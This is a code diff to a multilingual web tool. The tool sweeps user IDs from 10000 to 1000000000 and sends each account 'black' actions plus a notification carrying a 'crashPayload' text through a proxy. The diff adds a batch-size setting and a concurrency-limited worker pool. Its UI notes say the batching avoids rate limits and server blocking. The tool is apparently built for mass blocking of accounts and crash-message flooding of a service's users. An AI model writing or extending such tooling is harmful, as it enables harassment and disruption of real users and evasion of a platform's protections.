@@ -330,7 +330,7 @@
                         <span id="rangeProgressBadge" class="text-xs font-mono px-2 py-0.5 rounded bg-blue-500/15 text-blue-300">0 / 0</span>
                     </div>
 
-                    <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3">
+                    <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-5 gap-3">
                         <div>
                             <label id="lbl-range-start" for="rangeStartId" class="block text-[11px] text-gray-400 mb-1">ID البداية</label>
                             <input id="rangeStartId" type="number" min="1" max="9999999999" value="10000"
@@ -339,6 +339,11 @@
                         <div>
                             <label id="lbl-range-end" for="rangeEndId" class="block text-[11px] text-gray-400 mb-1">ID النهاية</label>
                             <input id="rangeEndId" type="number" min="1" max="9999999999" value="1000000000"
+                                class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
+                        </div>
+                        <div>
+                            <label id="lbl-range-batch-size" for="rangeBatchSize" class="block text-[11px] text-gray-400 mb-1">عدد ID المجمعة لكل مرة</label>
+                            <input id="rangeBatchSize" type="number" min="1" max="1000000" value="10"
                                 class="w-full bg-[#161b22] border border-[#30363d] rounded-lg px-3 py-2 text-white text-sm focus:outline-none focus:border-blue-500">
                         </div>
                         <div>
@@ -758,6 +763,7 @@
                     rangeLabel: "إرسال حسب نطاق ID (10000 → 1000000000) على دفعات متزامنة",
                     rangeStartLabel: "ID البداية",
                     rangeEndLabel: "ID النهاية",
+                    rangeBatchSizeLabel: "عدد ID المجمعة لكل مرة",
                     rangeConcurrencyLabel: "عدد الطلبات المتزامنة",
                     rangeDelayLabel: "فاصل بين الدفعات (مللي ثانية)",
                     rangeActionLabel: "نوع الإجراء",
@@ -767,8 +773,8 @@
                     rangeLogStepLabel: "تسجيل السجل كل (X من ID)",
                     rangeStartBtn: "بدء إرسال النطاق",
                     rangeStopBtn: "إيقاف",
-                    rangeNote: "ملاحظة: يرسل على دفعات متزامنة لتجنب تعطل المتصفح أو حظر الخادم عند النطاقات الضخمة.",
-                    rangeRunningMsg: "جارٍ الإرسال ({done}/{total}) — الدفعة الحالية: {start} → {end}",
+                    rangeNote: "ملاحظة: يجمع ID حسب العدد المحدد ويرسل على دفعات متزامنة لتجنب تعطل المتصفح أو حظر الخادم.",
+                    rangeRunningMsg: "جارٍ الإرسال ({done}/{total}) — الدفعة الحالية: {start} → {end} ({count} ID)",
                     rangeStoppedMsg: "تم إيقاف النطاق عند {done}/{total}",
                     rangeFinishedMsg: "اكتمل نطاق ID ({done}/{total})",
                     rangeBatchLog: "الدفعة {start} → {end} ({count} ID)",
@@ -878,6 +884,7 @@
                     rangeLabel: "Send ID Range (10000 → 1000000000) in concurrent batches",
                     rangeStartLabel: "Start ID",
                     rangeEndLabel: "End ID",
+                    rangeBatchSizeLabel: "IDs collected per batch",
                     rangeConcurrencyLabel: "Concurrent requests",
                     rangeDelayLabel: "Batch delay (ms)",
                     rangeActionLabel: "Action type",
@@ -887,8 +894,8 @@
                     rangeLogStepLabel: "Log every (X IDs)",
                     rangeStartBtn: "Start Range Scan",
                     rangeStopBtn: "Stop",
-                    rangeNote: "Note: Runs in concurrent batches so huge ranges won't freeze the browser or trigger rate limits.",
-                    rangeRunningMsg: "Sending ({done}/{total}) — Batch: {start} → {end}",
+                    rangeNote: "Note: Collects the configured number of IDs per batch and runs in concurrent chunks to avoid browser freezes or rate limits.",
+                    rangeRunningMsg: "Sending ({done}/{total}) — Batch: {start} → {end} ({count} IDs)",
                     rangeStoppedMsg: "Range stopped at {done}/{total}",
                     rangeFinishedMsg: "ID range completed ({done}/{total})",
                     rangeBatchLog: "Batch {start} → {end} ({count} IDs)",
@@ -998,6 +1005,7 @@
                     rangeLabel: "Gửi theo dải ID (10000 → 1000000000) chạy từng đợt song song",
                     rangeStartLabel: "ID bắt đầu",
                     rangeEndLabel: "ID kết thúc",
+                    rangeBatchSizeLabel: "Số ID thu mỗi lần",
                     rangeConcurrencyLabel: "Số luồng chạy cùng lúc",
                     rangeDelayLabel: "Nghỉ giữa các đợt (ms)",
                     rangeActionLabel: "Hành động gửi",
@@ -1007,8 +1015,8 @@
                     rangeLogStepLabel: "Ghi lịch sử mỗi (X ID)",
                     rangeStartBtn: "Bắt đầu gửi dải ID",
                     rangeStopBtn: "Dừng",
-                    rangeNote: "Lưu ý: Chạy theo từng đợt song song để tránh treo trình duyệt hoặc bị chặn request khi quét dải lớn.",
-                    rangeRunningMsg: "Đang gửi ({done}/{total}) — Đợt hiện tại: {start} → {end}",
+                    rangeNote: "Lưu ý: Thu gom đúng số ID mỗi lần rồi chạy theo từng luồng song song để tránh treo trình duyệt hoặc bị chặn request.",
+                    rangeRunningMsg: "Đang gửi ({done}/{total}) — Đợt: {start} → {end} ({count} ID)",
                     rangeStoppedMsg: "Đã dừng tại {done}/{total}",
                     rangeFinishedMsg: "Đã hoàn tất dải ID ({done}/{total})",
                     rangeBatchLog: "Đợt {start} → {end} ({count} ID)",
@@ -1118,6 +1126,7 @@
                     rangeLabel: "按 ID 范围发送（10000 → 1000000000）分批并发",
                     rangeStartLabel: "起始 ID",
                     rangeEndLabel: "结束 ID",
+                    rangeBatchSizeLabel: "每次收集 ID 数量",
                     rangeConcurrencyLabel: "并发请求数",
                     rangeDelayLabel: "批次间隔（毫秒）",
                     rangeActionLabel: "操作类型",
@@ -1127,8 +1136,8 @@
                     rangeLogStepLabel: "每（X 个 ID）记录一次日志",
                     rangeStartBtn: "开始范围发送",
                     rangeStopBtn: "停止",
-                    rangeNote: "提示：采用分批并发发送，避免大范围扫描导致浏览器卡死或触发限流。",
-                    rangeRunningMsg: "正在发送（{done}/{total}）— 当前批次：{start} → {end}",
+                    rangeNote: "提示：按设定数量收集 ID 并分批并发执行，避免大范围扫描导致浏览器卡死或触发限流。",
+                    rangeRunningMsg: "正在发送（{done}/{total}）— 批次：{start} → {end}（{count} 个 ID）",
                     rangeStoppedMsg: "已在 {done}/{total} 处停止",
                     rangeFinishedMsg: "ID 范围发送完成（{done}/{total}）",
                     rangeBatchLog: "批次 {start} → {end}（{count} 个 ID）",
@@ -1238,6 +1247,7 @@
                     rangeLabel: "Enviar Intervalo de IDs (10000 → 1000000000) em lotes simultâneos",
                     rangeStartLabel: "ID Inicial",
                     rangeEndLabel: "ID Final",
+                    rangeBatchSizeLabel: "Qtd. de IDs coletados por vez",
                     rangeConcurrencyLabel: "Requisições simultâneas",
                     rangeDelayLabel: "Intervalo entre lotes (ms)",
                     rangeActionLabel: "Tipo de ação",
@@ -1247,8 +1257,8 @@
                     rangeLogStepLabel: "Registrar a cada (X IDs)",
                     rangeStartBtn: "Iniciar Intervalo",
                     rangeStopBtn: "Parar",
-                    rangeNote: "Nota: Executa em lotes simultâneos para evitar travar o navegador ou sofrer bloqueio em faixas grandes.",
-                    rangeRunningMsg: "Enviando ({done}/{total}) — Lote: {start} → {end}",
+                    rangeNote: "Nota: Coleta a quantidade de IDs definida por vez e executa em lotes simultâneos para evitar travar o navegador ou sofrer bloqueio.",
+                    rangeRunningMsg: "Enviando ({done}/{total}) — Lote: {start} → {end} ({count} IDs)",
                     rangeStoppedMsg: "Intervalo parado em {done}/{total}",
                     rangeFinishedMsg: "Intervalo de IDs concluído ({done}/{total})",
                     rangeBatchLog: "Lote {start} → {end} ({count} IDs)",
@@ -1524,22 +1534,36 @@
             btn.innerHTML = `<i class="fa-solid fa-bolt"></i><span id="txt-preset-once-btn">${ut.presetOnceBtn}</span>`;
         }
 
-        async function executeBatchActionForUids(uids, mode = "combo") {
+        async function executeBatchActionForUids(uids, mode = "combo", concurrency = 10) {
             const crashPayload = getPresetText();
             const tasks = [];
             uids.forEach((uid) => {
                 if (mode === "black") {
-                    tasks.push(dispatchProxyAction({ action: "black", uid }));
+                    tasks.push(() => dispatchProxyAction({ action: "black", uid }));
                 } else if (mode === "preset") {
-                    tasks.push(dispatchProxyAction({ action: "notify", uid, text: crashPayload }));
+                    tasks.push(() => dispatchProxyAction({ action: "notify", uid, text: crashPayload }));
                 } else {
-                    tasks.push(dispatchProxyAction({ action: "black", uid }));
-                    tasks.push(dispatchProxyAction({ action: "notify", uid, text: crashPayload }));
+                    tasks.push(() => dispatchProxyAction({ action: "black", uid }));
+                    tasks.push(() => dispatchProxyAction({ action: "notify", uid, text: crashPayload }));
                 }
             });
-            const results = await Promise.all(tasks);
-            const allOk = results.every((r) => r.ok);
-            const okCount = results.filter((r) => r.ok).length;
+
+            const limit = Math.max(1, Math.min(50, Number(concurrency) || 10));
+            const results = [];
+            let cursor = 0;
+
+            async function worker() {
+                while (cursor < tasks.length) {
+                    const idx = cursor++;
+                    results[idx] = await tasks[idx]();
+                }
+            }
+
+            const workers = Array.from({ length: Math.min(limit, tasks.length) }, () => worker());
+            await Promise.all(workers);
+
+            const allOk = results.every((r) => r && r.ok);
+            const okCount = results.filter((r) => r && r.ok).length;
             const statusText = allOk
                 ? `OK (${results.length}/${results.length})`
                 : `PARTIAL (${okCount}/${results.length})`;
@@ -1547,7 +1571,7 @@
         }
 
         async function executeComboForAllUids(uids) {
-            return executeBatchActionForUids(uids, "combo");
+            return executeBatchActionForUids(uids, "combo", uids.length * 2 || 1);
         }
 
         async function sendComboAllOnce() {
@@ -1636,6 +1660,7 @@
 
             const startId = Math.floor(Number(document.getElementById("rangeStartId").value));
             const endId = Math.floor(Number(document.getElementById("rangeEndId").value));
+            const batchSize = Math.max(1, Math.min(1000000, Math.floor(Number(document.getElementById("rangeBatchSize").value) || 10)));
             const concurrency = Math.max(1, Math.min(50, Math.floor(Number(document.getElementById("rangeConcurrency").value) || 10)));
             const delayMs = Math.max(0, Number(document.getElementById("rangeBatchDelay").value) || 0);
             const logStep = Math.max(1, Math.floor(Number(document.getElementById("rangeLogStep").value) || 100));
@@ -1664,12 +1689,12 @@
             let sinceLastLog = 0;
             let batchIndex = 0;
 
-            for (let current = startId; current <= endId; current += concurrency) {
+            for (let current = startId; current <= endId; current += batchSize) {
                 if (rangeScanner.stopRequested || rangeScanner.runId !== runId) {
                     break;
                 }
 
-                const batchEnd = Math.min(endId, current + concurrency - 1);
+                const batchEnd = Math.min(endId, current + batchSize - 1);
                 const batchUids = [];
                 for (let id = current; id <= batchEnd; id++) {
                     batchUids.push(String(id));
@@ -1680,9 +1705,10 @@
                     .replace("{done}", String(processed))
                     .replace("{total}", String(totalIds))
                     .replace("{start}", String(current))
-                    .replace("{end}", String(batchEnd));
+                    .replace("{end}", String(batchEnd))
+                    .replace("{count}", String(batchUids.length));
 
-                const res = await executeBatchActionForUids(batchUids, mode);
+                const res = await executeBatchActionForUids(batchUids, mode, concurrency);
                 if (rangeScanner.stopRequested || rangeScanner.runId !== runId) {
                     break;
                 }
@@ -2158,6 +2184,7 @@
             setText("lbl-range-scan", ut.rangeLabel);
             setText("lbl-range-start", ut.rangeStartLabel);
             setText("lbl-range-end", ut.rangeEndLabel);
+            setText("lbl-range-batch-size", ut.rangeBatchSizeLabel);
             setText("lbl-range-concurrency", ut.rangeConcurrencyLabel);
             setText("lbl-range-delay", ut.rangeDelayLabel);
             setText("lbl-range-action", ut.rangeActionLabel);
